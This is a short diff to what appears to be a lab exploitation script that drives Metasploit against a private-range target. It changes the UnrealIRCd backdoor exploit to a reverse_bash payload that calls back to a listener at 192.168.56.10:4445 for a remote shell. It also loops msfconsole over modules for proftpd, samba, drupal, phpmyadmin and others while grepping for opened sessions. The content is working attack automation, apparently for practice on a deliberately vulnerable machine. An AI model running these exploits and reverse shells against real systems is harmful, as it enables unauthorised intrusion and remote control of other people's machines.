@@ -28,7 +28,7 @@ setg LHOST 192.168.56.10
 setg LPORT 4445
 use exploit/unix/irc/unreal_ircd_3281_backdoor
 set RPORT 6697
-set PAYLOAD cmd/unix/reverse
+set PAYLOAD cmd/unix/reverse_bash
 run
 sleep 25
 sessions -l
@@ -162,7 +162,9 @@ for m in proftpd unreal ssh_login samba_pipename continuum drupal phpmyadmin php
   echo "=== 2.$m start ==="
   timeout 120 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
-  grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module|Login Successful|Login Failed|Success: " "$D/$m.log" | tail -3
+  grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module|Login Successful|Login Failed|Success: |\[-\]|\[\+\]" "$D/$m.log" | tail -8
+  echo "--- $m full log tail"
+  tail -18 "$D/$m.log"
   echo
 done
 
